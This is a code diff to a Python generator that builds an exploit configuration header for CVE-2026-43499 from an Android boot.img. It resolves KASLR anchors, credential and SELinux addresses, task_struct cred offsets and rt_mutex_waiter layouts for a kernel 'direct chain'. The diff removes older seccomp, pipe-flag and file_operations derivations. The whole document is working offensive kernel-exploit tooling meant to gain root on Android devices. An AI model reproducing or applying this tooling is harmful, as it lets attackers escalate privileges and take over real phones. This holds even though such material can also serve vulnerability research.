@@ -71,18 +71,8 @@ def parse_int(value: Any, name: str) -> int:
     return result
 
 
-def is_power_of_two(value: int) -> bool:
-    return value > 0 and value & (value - 1) == 0
-
-
 def is_canonical_kernel_pointer(value: int) -> bool:
     return (value >> 48) == 0xFFFF and value >= 0xFFFF000000000000
-
-
-def c_string_literal(value: str) -> str:
-    if "\x00" in value or "\n" in value or "\r" in value:
-        fail("C 字符串含 NUL/换行")
-    return json.dumps(value, ensure_ascii=False)
 
 
 def read_cstr(data: bytes, off: int, max_len: int = 4096) -> str:
@@ -207,12 +197,12 @@ def extract_ikconfig(kernel: bytes) -> tuple[str, dict[str, str], dict[str, Any]
         "CONFIG_ARM64_VA_BITS",
         "CONFIG_ARM64_PA_BITS",
         "CONFIG_ARM64_4K_PAGES",
-        "CONFIG_PGTABLE_LEVELS",
-        "CONFIG_NR_CPUS",
     }
     missing = sorted(required - config.keys())
     if missing:
         fail(f"IKCONFIG 缺少必要项: {missing}")
+    if config["CONFIG_ARM64_4K_PAGES"] != "y":
+        fail("最终 direct 链只支持 CONFIG_ARM64_4K_PAGES=y")
     meta = {
         "起始偏移": f"0x{starts[0]:x}",
         "结束偏移": f"0x{ends[0]:x}",
@@ -244,23 +234,6 @@ class KallsymsInfo:
         if len(values) != 1:
             fail(f"kallsyms 符号 {name!r} 候选不唯一: {[hex(x) for x in values]}")
         return values[0]
-
-    def containing(self, fragments: Iterable[str], description: str) -> int:
-        fragments = tuple(fragments)
-        values = sorted(
-            {
-                off
-                for _, _, name, off in self.symbols
-                if all(fragment in name for fragment in fragments)
-            }
-        )
-        if len(values) != 1:
-            fail(
-                f"kallsyms {description} 候选不唯一: fragments={fragments}, "
-                f"offsets={[hex(x) for x in values]}"
-            )
-        return values[0]
-
 
 def _valid_token_table_start(
     data: bytes, token_index_off: int, offsets: tuple[int, ...]
@@ -821,23 +794,6 @@ class BTFInfo:
             )
         return values[0]
 
-    def nested_field(self, struct_name: str, path: tuple[str, ...]) -> int:
-        current = self.struct(struct_name)
-        total = 0
-        for field_name in path:
-            direct = [m for m in current.members if m.name == field_name]
-            if len(direct) != 1:
-                fail(f"BTF 嵌套路径 {struct_name}.{'.'.join(path)} 在 {field_name} 不唯一")
-            member = direct[0]
-            if member.bit_offset & 7:
-                fail("BTF 嵌套字段不是字节对齐")
-            total += member.bit_offset // 8
-            next_id = self.unwrap(member.type_id)
-            next_type = self.types[next_id]
-            assert next_type is not None
-            current = next_type
-        return total
-
     def direct_member(self, struct_name: str, field_name: str) -> BTFMember:
         typ = self.struct(struct_name)
         matches = [member for member in typ.members if member.name == field_name]
@@ -1131,50 +1087,21 @@ def validate_btf_consumer_layout(btf: BTFInfo) -> None:
                 f"size={actual}, expected={expected}"
             )
 
-    require_size("lsm_blob_sizes", "lbs_cred", 4)
-    id_fields = ("uid", "gid", "suid", "sgid", "euid", "egid", "fsuid", "fsgid")
-    id_base = btf.field("cred", id_fields[0])
-    for index, name in enumerate(id_fields):
-        require_size("cred", name, 4)
-        if btf.field("cred", name) != id_base + index * 4:
-            fail("cred uid/gid 八字段不再是消费端要求的连续 32 字节")
-    cap_fields = (
-        "cap_inheritable", "cap_permitted", "cap_effective", "cap_bset", "cap_ambient",
-    )
-    cap_base = btf.field("cred", cap_fields[0])
-    for index, name in enumerate(cap_fields):
-        require_size("cred", name, 8)
-        if btf.field("cred", name) != cap_base + index * 8:
-            fail("cred 五组 capability 不再是消费端要求的连续 40 字节")
-    require_size("cred", "securebits", 4)
-    require_size("cred", "security", 8)
     require_size("selinux_state", "enforcing", 1)
-    for name, expected in (
-        ("pid", 4), ("tgid", 4), ("atomic_flags", 8),
-        ("real_cred", 8), ("cred", 8),
-    ):
+    for name, expected in (("real_cred", 8), ("cred", 8)):
         require_size("task_struct", name, expected)
-    require_size("thread_info", "flags", 8)
-    for name, expected in (("mode", 4), ("filter_count", 4), ("filter", 8)):
-        require_size("seccomp", name, expected)
-    for name in ("osid", "sid"):
-        require_size("task_security_struct", name, 4)
     for name in ("uclamp_req", "uclamp"):
         require_size("task_struct", name, 8)
-    for name in (
-        "owner", "llseek", "read", "write", "read_iter", "write_iter",
-        "unlocked_ioctl", "compat_ioctl", "mmap", "open", "release",
-        "splice_read", "show_fdinfo",
-    ):
-        require_size("file_operations", name, 8)
-    require_size("miscdevice", "fops", 8)
+    for name in ("task", "lock", "ww_ctx"):
+        require_size("rt_mutex_waiter", name, 8)
+    require_size("rt_mutex_waiter", "wake_state", 4)
+    require_size("rt_waiter_node", "prio", 4)
+    require_size("rt_waiter_node", "deadline", 8)
 
 
 PROFILE_FIELDS = {
     "p0_phys_offset",
     "p0_kernel_phys_load",
-    "target_device_path",
-    "direct_root_cpu",
 }
 PSELECT_ROUTE_NFDS = 320
 
@@ -1189,17 +1116,12 @@ def load_profile(path: Path) -> dict[str, Any]:
     missing = sorted(PROFILE_FIELDS - set(raw))
     unknown = sorted(set(raw) - PROFILE_FIELDS)
     if missing or unknown:
-        fail(f"profile 必须且只能包含四个字段: missing={missing}, unknown={unknown}")
+        fail(f"profile 必须且只能包含两个字段: missing={missing}, unknown={unknown}")
 
     profile = {
         "p0_phys_offset": parse_int(raw["p0_phys_offset"], "p0_phys_offset"),
         "p0_kernel_phys_load": parse_int(raw["p0_kernel_phys_load"], "p0_kernel_phys_load"),
-        "target_device_path": str(raw["target_device_path"]),
-        "direct_root_cpu": parse_int(raw["direct_root_cpu"], "direct_root_cpu"),
     }
-    path_text = profile["target_device_path"]
-    if not path_text.startswith("/dev/") or not re.fullmatch(r"/[A-Za-z0-9_./-]+", path_text):
-        fail("target_device_path 必须是 /dev/... 绝对路径")
     return profile
 
 
@@ -1218,8 +1140,6 @@ def complete_profile(
         fail("p0_kernel_phys_load 小于 p0_phys_offset")
     if profile["p0_kernel_phys_load"] + image_size > max_phys:
         fail("kernel Image 超出物理地址位宽")
-    if profile["direct_root_cpu"] >= int(config["CONFIG_NR_CPUS"], 0):
-        fail("direct_root_cpu 超出 CONFIG_NR_CPUS")
     return {**profile, "p0_page_offset": page_offset}
 
 
@@ -1430,229 +1350,6 @@ def derive_pselect_layout(
     return result, dis
 
 
-def derive_tif_seccomp_bit(text: str, task_seccomp_off: int) -> int:
-    if not re.search(rf"\bstr\s+w1,\s*\[x0,\s*#0x{task_seccomp_off:x}\]", text, re.I):
-        fail("seccomp_assign_mode 未按 BTF task.seccomp offset 写 mode")
-    aliases = set(re.findall(r"\bmov\s+(x\d+),\s*x0\b", text, re.I))
-    if len(aliases) != 1:
-        fail("seccomp_assign_mode 的 task 参数别名不唯一")
-    task_reg = next(iter(aliases)).lower()
-    lines = text.splitlines()
-    set_masks: set[int] = set()
-    llsc_masks: set[int] = set()
-    for index, line in enumerate(lines):
-        mov = re.search(r"\bmov\s+w(\d+),\s*#0x([0-9a-f]+)", line, re.I)
-        if mov:
-            value = int(mov.group(2), 16)
-            nearby = "\n".join(lines[index + 1:index + 4])
-            if is_power_of_two(value) and re.search(
-                rf"\bstset\s+x{mov.group(1)},\s*\[{task_reg}\]", nearby, re.I
-            ):
-                set_masks.add(value)
-        orr = re.search(r"\borr\s+(x\d+),\s*\1,\s*#0x([0-9a-f]+)", line, re.I)
-        if orr:
-            value = int(orr.group(2), 16)
-            nearby = "\n".join(lines[index + 1:index + 4])
-            if is_power_of_two(value) and re.search(
-                rf"\bstxr\s+w\d+,\s*{orr.group(1)},\s*\[{task_reg}\]", nearby, re.I
-            ):
-                llsc_masks.add(value)
-    masks = set_masks & llsc_masks
-    if len(masks) != 1:
-        fail(
-            f"TIF_SECCOMP 同一 task.flags 数据流候选不唯一: "
-            f"atomic={sorted(set_masks)}, llsc={sorted(llsc_masks)}"
-        )
-    mask = next(iter(masks))
-    return mask.bit_length() - 1
-
-
-def derive_pfa_no_new_privs_bit(text: str, atomic_flags_off: int) -> int:
-    current_regs = set(re.findall(r"\bmrs\s+(x\d+),\s*SP_EL0\b", text, re.I))
-    lines = text.splitlines()
-    read_masks: set[int] = set()
-    write_masks: set[int] = set()
-    for base in current_regs:
-        for index, line in enumerate(lines):
-            load = re.search(
-                rf"\bldr\s+(x\d+),\s*\[{base},\s*#0x{atomic_flags_off:x}\]", line, re.I
-            )
-            if load:
-                nearby = "\n".join(lines[index + 1:index + 4])
-                match = re.search(
-                    rf"\band\s+x0,\s*{load.group(1)},\s*#0x([0-9a-f]+)", nearby, re.I
-                )
-                if match and is_power_of_two(int(match.group(1), 16)):
-                    read_masks.add(int(match.group(1), 16))
-            address = re.search(
-                rf"\badd\s+(x\d+),\s*{base},\s*#0x{atomic_flags_off:x}", line, re.I
-            )
-            if address:
-                nearby_lines = lines[index + 1:index + 7]
-                for j, candidate in enumerate(nearby_lines):
-                    mov = re.search(r"\bmov\s+w(\d+),\s*#0x([0-9a-f]+)", candidate, re.I)
-                    if not mov:
-                        continue
-                    value = int(mov.group(2), 16)
-                    tail = "\n".join(nearby_lines[j + 1:j + 4])
-                    if is_power_of_two(value) and re.search(
-                        rf"\bstset\s+x{mov.group(1)},\s*\[{address.group(1)}\]", tail, re.I
-                    ):
-                        write_masks.add(value)
-    masks = read_masks & write_masks
-    if len(masks) != 1:
-        fail(
-            "PFA_NO_NEW_PRIVS current->atomic_flags 数据流不唯一: "
-            f"read={sorted(read_masks)}, write={sorted(write_masks)}"
-        )
-    mask = next(iter(masks))
-    return mask.bit_length() - 1
-
-
-def derive_pipe_merge_flag(text: str, flags_off: int, pipe_buffer_size: int) -> int:
-    matches: set[int] = set()
-    lines = text.splitlines()
-    for i, line in enumerate(lines):
-        load = re.search(
-            rf"\bldrb\s+(w\d+),\s*\[x\d+,\s*#0x{flags_off:x}\]", line, re.I
-        )
-        if not load:
-            continue
-        reg = load.group(1)
-        nearby = "\n".join(lines[i + 1:i + 5])
-        bit = re.search(rf"\btbz\s+{reg},\s*#0x([0-9a-f]+)", nearby, re.I)
-        if bit:
-            matches.add(1 << int(bit.group(1), 16))
-    if len(matches) != 1:
-        fail(f"PIPE_BUF_FLAG_CAN_MERGE 候选不唯一: {sorted(matches)}")
-    value = next(iter(matches))
-    if not re.search(rf"\bmov\s+w\d+,\s*#0x{pipe_buffer_size:x}\b", text, re.I):
-        fail("pipe_write 未用 BTF sizeof(pipe_buffer) 计算 ring 元素")
-    stored: set[int] = set()
-    for index, line in enumerate(lines):
-        mov = re.search(r"\bmov\s+w(\d+),\s*#0x([0-9a-f]+)", line, re.I)
-        if not mov:
-            continue
-        candidate_value = int(mov.group(2), 16)
-        window = lines[index + 1:index + 16]
-        for j, candidate in enumerate(window):
-            csel = re.search(
-                rf"\bcsel\s+(w\d+),\s*w{mov.group(1)},\s*w\d+,\s*(?:eq|ne)\b",
-                candidate, re.I,
-            )
-            if not csel:
-                continue
-            if re.search(
-                rf"\bstr\s+{csel.group(1)},\s*\[x\d+,\s*#0x{flags_off:x}\]",
-                "\n".join(window[j + 1:j + 4]), re.I,
-            ):
-                stored.add(candidate_value)
-    if stored != {value}:
-        fail(
-            "pipe_write merge bit 未与新 pipe_buffer.flags store 数据流唯一闭合: "
-            f"tested=0x{value:x}, stored={sorted(stored)}"
-        )
-    return value
-
-
-def locate_ashmem_fops(
-    kernel: bytes,
-    kallsyms: KallsymsInfo,
-    btf: BTFInfo,
-) -> tuple[int, dict[str, int]]:
-    fragments = {
-        "llseek": "fops_llseek",
-        "read_iter": "fops_read_iter",
-        "unlocked_ioctl": "fops_ioctl",
-        "compat_ioctl": "fops_compat_ioctl",
-        "mmap": "fops_mmap",
-        "open": "fops_open",
-        "release": "fops_release",
-        "show_fdinfo": "fops_show_fdinfo",
-    }
-    wrappers: dict[str, int] = {}
-    for field_name, fragment in fragments.items():
-        wrappers[field_name] = kallsyms.containing(
-            ("kernel10miscdevice", fragment, "ashmem_rust6Ashmem"),
-            f"Rust ashmem {fragment}",
-        )
-    base = kallsyms.relative_base
-    ioctl_field = btf.field("file_operations", "unlocked_ioctl")
-    needle = struct.pack("<Q", base + wrappers["unlocked_ioctl"])
-    candidates: list[int] = []
-    pos = 0
-    while True:
-        pos = kernel.find(needle, pos)
-        if pos < 0:
-            break
-        table = pos - ioctl_field
-        if table >= 0 and table % 8 == 0:
-            ok = all(
-                table + btf.field("file_operations", field_name) + 8 <= len(kernel)
-                and u64(kernel, table + btf.field("file_operations", field_name))
-                    == base + sym_off
-                for field_name, sym_off in wrappers.items()
-            )
-            if ok:
-                candidates.append(table)
-        pos += 1
-    candidates = sorted(set(candidates))
-    if len(candidates) != 1:
-        fail(f"Rust ASHMEM_FOPS 静态表候选不唯一: {[hex(x) for x in candidates]}")
-    return candidates[0], wrappers
-
-
-def derive_target_device_fops(
-    kernel: bytes,
-    kallsyms: KallsymsInfo,
-    btf: BTFInfo,
-    device_path: str,
-) -> tuple[int, int, str, str]:
-    """Resolve miscdevice.fops and its table from the /dev node basename."""
-    basename = Path(device_path).name
-    token = basename.lower().replace("-", "_")
-    base = kallsyms.relative_base
-    name_field = btf.field("miscdevice", "name")
-    fops_field = btf.field("miscdevice", "fops")
-    misc_size = btf.size("miscdevice")
-    names_by_offset: dict[int, list[str]] = {}
-    for _, _, name, off in kallsyms.symbols:
-        names_by_offset.setdefault(off, []).append(name)
-
-    matches: list[tuple[int, int, str, str]] = []
-    for _, _, misc_name, misc_off in kallsyms.symbols:
-        normalized = misc_name.lower().replace("-", "_")
-        if token not in normalized or "misc" not in normalized:
-            continue
-        if misc_off + misc_size > len(kernel):
-            continue
-        name_ptr = u64(kernel, misc_off + name_field)
-        if not (base <= name_ptr < base + len(kernel)):
-            continue
-        try:
-            registered_name = read_cstr(kernel, name_ptr - base)
-        except GenerationError:
-            continue
-        if registered_name != basename:
-            continue
-        fops_ptr = u64(kernel, misc_off + fops_field)
-        fops_off = fops_ptr - base
-        for fops_name in names_by_offset.get(fops_off, []):
-            fops_normalized = fops_name.lower().replace("-", "_")
-            if token in fops_normalized and "fops" in fops_normalized:
-                matches.append(
-                    (misc_off + fops_field, fops_off, misc_name, fops_name)
-                )
-
-    matches = list(dict.fromkeys(matches))
-    if len(matches) != 1:
-        fail(
-            f"无法从 {device_path} 唯一恢复 misc/fops: "
-            f"{[(m, f) for _, _, m, f in matches]}"
-        )
-    return matches[0]
-
-
 def _materialized_address(text: str, register: str, address: int) -> bool:
     lines = text.splitlines()
     page = address & ~0xFFF
@@ -1802,59 +1499,6 @@ def locate_slide_objects(
         "SLIDE_NFULNL_LOGGER_OFF": logger,
         "SLIDE_LOGGERS_0_1_OFF": loggers_0_1,
         "SLIDE_RANDOM_BOOT_ID_DATA_OFF": candidates[0],
-        "SLIDE_SYSCTL_BOOTID_OFF": sysctl_bootid,
-        "SLIDE_LOGGERS_0_1_ENUM_VALUE": logger_registration["nf_log_type_ulog"],
-    }
-
-
-def derive_security_capable_head(
-    kernel: bytes,
-    kallsyms: KallsymsInfo,
-    btf: BTFInfo,
-) -> int:
-    table = kallsyms.one("static_calls_table")
-    capable = btf.field("lsm_static_calls_table", "capable")
-    result = table + capable
-    capability_hooks = kallsyms.one("capability_hooks")
-    scalls = btf.field("security_hook_list", "scalls")
-    static_call_slot = u64(kernel, capability_hooks + scalls)
-    expected_slot = kallsyms.relative_base + result
-    if static_call_slot != expected_slot:
-        fail("security capable 静态调用槽不匹配")
-    return result
-
-
-def derive_kmalloc_pipe_stride(
-    kernel: bytes,
-    kallsyms: KallsymsInfo,
-    btf: BTFInfo,
-    alloc_pipe_disasm: str,
-) -> tuple[int, dict[str, int]]:
-    request = btf.size("pipe_inode_info")
-    if not re.search(rf"\bmov\s+w2,\s*#0x{request:x}\b", alloc_pipe_disasm, re.I):
-        fail("alloc_pipe_info 的 kmalloc request 未与 BTF sizeof(pipe_inode_info) 闭合")
-    if not (8 <= request <= 192):
-        fail("当前生成器只实现并验证 <=192 的 kmalloc_size_index 映射")
-    size_index = kallsyms.one("kmalloc_size_index")
-    index_slot = (request - 1) // 8
-    if size_index + index_slot >= len(kernel):
-        fail("kmalloc_size_index 越界")
-    bucket_index = kernel[size_index + index_slot]
-    info_base = kallsyms.one("kmalloc_info")
-    info_size = btf.size("kmalloc_info_struct")
-    size_field = btf.field("kmalloc_info_struct", "size")
-    entry = info_base + bucket_index * info_size
-    if entry + size_field + 8 > len(kernel):
-        fail("kmalloc_info bucket 越界")
-    stride = u64(kernel, entry + size_field)
-    if stride < request or stride > 4096 or stride & 7:
-        fail(f"kmalloc_info 推出的 pipe stride 非法: 0x{stride:x}")
-    return stride, {
-        "request": request,
-        "size_index_slot": index_slot,
-        "bucket_index": bucket_index,
-        "kmalloc_info_entry": entry,
-        "stride": stride,
     }
 
 
@@ -1896,16 +1540,7 @@ def build_header(
     kallsyms: KallsymsInfo,
     btf: BTFInfo,
     pselect: dict[str, int],
-    target_misc_fops: int,
-    target_fops: int,
-    ashmem_fops: int,
-    ashmem_wrappers: dict[str, int],
     slides: dict[str, int],
-    security_capable_head: int,
-    tif_bit: int,
-    pfa_bit: int,
-    pipe_merge_flag: int,
-    pipe_stride: int,
 ) -> str:
     h = TargetHeader()
     base = kallsyms.relative_base
@@ -1925,57 +1560,26 @@ def build_header(
     ):
         h.number(macro, profile[key], "ULL")
     h.number("PSELECT_WAITER_WORD_SHIFT", pselect["PSELECT_WAITER_WORD_SHIFT"], decimal=True)
-    h.add("TARGET_DEVICE_PATH", c_string_literal(str(profile["target_device_path"])))
-    h.number("DIRECT_ROOT_CPU", profile["direct_root_cpu"], "U", decimal=True)
 
     h.section("kernel image addresses")
-    address("ASHMEM_MISC_FOPS", target_misc_fops)
-    address("TARGET_FOPS", target_fops)
-    address("ASHMEM_FOPS", ashmem_fops)
-    for macro, field_name in (
-        ("ASHMEM_IOCTL", "unlocked_ioctl"),
-        ("ASHMEM_COMPAT_IOCTL", "compat_ioctl"),
-        ("ASHMEM_MMAP", "mmap"),
-        ("ASHMEM_OPEN", "open"),
-        ("ASHMEM_RELEASE", "release"),
-        ("ASHMEM_SHOW_FDINFO", "show_fdinfo"),
-    ):
-        address(macro, ashmem_wrappers[field_name])
     for macro, name in (
-        ("CONFIGFS_READ_ITER", "configfs_read_iter"),
-        ("CONFIGFS_BIN_WRITE_ITER", "configfs_bin_write_iter"),
-        ("COPY_SPLICE_READ", "copy_splice_read"),
-        ("NOOP_LLSEEK", "noop_llseek"),
         ("INIT_TASK", "init_task"),
         ("INIT_CRED", "init_cred"),
         ("ENTRY_TASK", "__entry_task"),
         ("PER_CPU_OFFSET", "__per_cpu_offset"),
-        ("INIT_UTS_NS", "init_uts_ns"),
-        ("EMPTY_ZERO_PAGE", "empty_zero_page"),
         ("ROOT_TASK_GROUP", "root_task_group"),
-        ("KMALLOC_CACHES", "kmalloc_caches"),
-        ("ANON_PIPE_BUF_OPS", "anon_pipe_buf_ops"),
     ):
         address(macro, symbol(name))
-    per_cpu_slot = symbol("__per_cpu_offset") + profile["direct_root_cpu"] * 8
-    h.number("DIRECT_PER_CPU_OFFSET_SLOT_OFF", per_cpu_slot, "ULL")
-    address("DIRECT_PER_CPU_OFFSET_SLOT", per_cpu_slot)
-    address(
-        "SELINUX_BLOB_SIZES",
-        symbol("selinux_blob_sizes") + btf.field("lsm_blob_sizes", "lbs_cred"),
-    )
     address(
         "SELINUX_ENFORCING",
         symbol("selinux_state") + btf.field("selinux_state", "enforcing"),
     )
-    address("SECURITY_CAPABLE_HEAD", security_capable_head)
 
     h.section("KASLR anchors")
     for macro, key in (
         ("SLIDE_NFULNL_LOGGER_IMAGE", "SLIDE_NFULNL_LOGGER_OFF"),
         ("SLIDE_LOGGERS_0_1_IMAGE", "SLIDE_LOGGERS_0_1_OFF"),
         ("SLIDE_RANDOM_BOOT_ID_DATA_IMAGE", "SLIDE_RANDOM_BOOT_ID_DATA_OFF"),
-        ("SLIDE_SYSCTL_BOOTID_IMAGE", "SLIDE_SYSCTL_BOOTID_OFF"),
     ):
         address(macro, slides[key])
     address("SLIDE_INIT_TASK_IMAGE", symbol("init_task"))
@@ -2021,70 +1625,12 @@ def build_header(
     ):
         h.number(macro, btf.field("task_struct", field_name))
 
-    h.section("configfs, task, cred, and seccomp")
+    h.section("task credential pointers")
     for macro, field_name in (
-        ("CFG_PAGE_OFF", "page"),
-        ("CFG_NEEDS_READ_FILL_OFF", "needs_read_fill"),
-        ("CFG_BIN_BUFFER_OFF", "bin_buffer"),
-        ("CFG_BIN_BUFFER_SIZE_OFF", "bin_buffer_size"),
-        ("CFG_CB_MAX_SIZE_OFF", "cb_max_size"),
-    ):
-        h.number(macro, btf.field("configfs_buffer", field_name), decimal=True)
-    for macro, field_name in (
-        ("TASK_PID_OFF", "pid"),
-        ("TASK_TGID_OFF", "tgid"),
-        ("TASK_ATOMIC_FLAGS_OFF", "atomic_flags"),
         ("TASK_REAL_CRED_OFF", "real_cred"),
         ("TASK_CRED_OFF", "cred"),
-        ("TASK_COMM_OFF", "comm"),
-        ("TASK_TASKS_OFF", "tasks"),
-        ("TASK_SECCOMP_OFF", "seccomp"),
     ):
         h.number(macro, btf.field("task_struct", field_name))
-    h.number("TASK_THREAD_INFO_FLAGS_OFF", btf.nested_field("task_struct", ("thread_info", "flags")))
-    for macro, field_name in (
-        ("CRED_UID_OFF", "uid"),
-        ("CRED_SECUREBITS_OFF", "securebits"),
-        ("CRED_CAPS_OFF", "cap_inheritable"),
-        ("CRED_SECURITY_OFF", "security"),
-    ):
-        h.number(macro, btf.field("cred", field_name), decimal=True)
-    h.number("SELINUX_CRED_OSID_OFF", btf.field("task_security_struct", "osid"), decimal=True)
-    h.number("SELINUX_CRED_SID_OFF", btf.field("task_security_struct", "sid"), decimal=True)
-    for macro, field_name in (
-        ("SECCOMP_MODE_OFF", "mode"),
-        ("SECCOMP_FILTER_COUNT_OFF", "filter_count"),
-        ("SECCOMP_FILTER_OFF", "filter"),
-    ):
-        h.number(macro, btf.field("seccomp", field_name))
-    h.number("TIF_SECCOMP_BIT", tif_bit, decimal=True)
-    h.number("PFA_NO_NEW_PRIVS_BIT", pfa_bit, decimal=True)
-
-    h.section("page, pipe, and file_operations")
-    h.number("STRUCT_PAGE_SIZE", btf.size("page"))
-    h.number("STRUCT_PAGE_COMPOUND_HEAD_OFF", btf.field("page", "compound_head"))
-    h.number("STRUCT_SLAB_CACHE_OFF", btf.field("slab", "slab_cache"))
-    h.number("STRUCT_PAGE_TYPE_OFF", btf.field("page", "page_type"))
-    h.number("PIPE_BUF_FLAG_CAN_MERGE", pipe_merge_flag)
-    h.number("PIPE_INODE_INFO_SIZE", pipe_stride)
-    h.number("PIPE_INODE_INFO_SLOTS_PER_PAGE", 4096 // pipe_stride, decimal=True)
-    h.number("PIPE_TMP_PAGE_OFF", btf.field("pipe_inode_info", "tmp_page"))
-    for macro, field_name in (
-        ("FOPS_OWNER_OFF", "owner"),
-        ("FOPS_LLSEEK_OFF", "llseek"),
-        ("FOPS_READ_OFF", "read"),
-        ("FOPS_WRITE_OFF", "write"),
-        ("FOPS_READ_ITER_OFF", "read_iter"),
-        ("FOPS_WRITE_ITER_OFF", "write_iter"),
-        ("FOPS_IOCTL_OFF", "unlocked_ioctl"),
-        ("FOPS_COMPAT_IOCTL_OFF", "compat_ioctl"),
-        ("FOPS_MMAP_OFF", "mmap"),
-        ("FOPS_OPEN_OFF", "open"),
-        ("FOPS_RELEASE_OFF", "release"),
-        ("FOPS_SPLICE_READ_OFF", "splice_read"),
-        ("FOPS_SHOW_FDINFO_OFF", "show_fdinfo"),
-    ):
-        h.number(macro, btf.field("file_operations", field_name))
     return h.render()
 
 
@@ -2115,7 +1661,7 @@ def make_parser() -> argparse.ArgumentParser:
         description="从 Android boot.img 生成 CVE-2026-43499 的精简 target.h",
     )
     parser.add_argument("--boot", type=Path, required=True, help="Android boot.img")
-    parser.add_argument("--profile", type=Path, required=True, help="四字段 profile JSON")
+    parser.add_argument("--profile", type=Path, required=True, help="两字段 profile JSON")
     parser.add_argument("-o", dest="output", type=Path, required=True, help="输出 target.h")
     parser.add_argument("--llvm-objdump", default="llvm-objdump", help="llvm-objdump 命令")
     return parser
@@ -2149,63 +1695,22 @@ def main(argv: list[str] | None = None) -> int:
                 btf,
                 PSELECT_ROUTE_NFDS,
             )
-            seccomp = disassemble_symbol(
-                args.llvm_objdump, kernel_path, kallsyms, "seccomp_assign_mode", 0x200
-            )
-            prctl = disassemble_symbol(
-                args.llvm_objdump, kernel_path, kallsyms, "__arm64_sys_prctl", 0x4000
-            )
-            pipe_write = disassemble_symbol(
-                args.llvm_objdump, kernel_path, kallsyms, "pipe_write", 0x1000
-            )
-            alloc_pipe = disassemble_symbol(
-                args.llvm_objdump, kernel_path, kallsyms, "alloc_pipe_info", 0x1000
-            )
-            tif_bit = derive_tif_seccomp_bit(
-                seccomp, btf.field("task_struct", "seccomp")
-            )
-            pfa_bit = derive_pfa_no_new_privs_bit(
-                prctl, btf.field("task_struct", "atomic_flags")
-            )
-            pipe_merge_flag = derive_pipe_merge_flag(
-                pipe_write, btf.field("pipe_buffer", "flags"), btf.size("pipe_buffer")
-            )
-            pipe_stride, _ = derive_kmalloc_pipe_stride(
-                boot.kernel, kallsyms, btf, alloc_pipe
-            )
             logger_registration, _ = derive_nf_logger_registration(
                 args.llvm_objdump, kernel_path, boot.kernel, kallsyms, btf
             )
 
-        ashmem_fops, ashmem_wrappers = locate_ashmem_fops(boot.kernel, kallsyms, btf)
-        target_misc_fops, target_fops, misc_name, fops_name = derive_target_device_fops(
-            boot.kernel, kallsyms, btf, profile["target_device_path"]
-        )
         slides = locate_slide_objects(boot.kernel, kallsyms, btf, logger_registration)
-        security_capable_head = derive_security_capable_head(
-            boot.kernel, kallsyms, btf
-        )
         header = build_header(
             profile,
             kallsyms,
             btf,
             pselect,
-            target_misc_fops,
-            target_fops,
-            ashmem_fops,
-            ashmem_wrappers,
             slides,
-            security_capable_head,
-            tif_bit,
-            pfa_bit,
-            pipe_merge_flag,
-            pipe_stride,
         )
         write_target(args.output, header)
         macro_count = len(re.findall(r"^#define ", header, re.M)) - 1
         print(f"生成成功: {args.output.resolve()}")
         print(f"kernel SHA-256: {boot.kernel_sha256}")
-        print(f"target symbols: {misc_name}, {fops_name}")
         print(f"target macros: {macro_count}")
         return 0
     except GenerationError as exc:
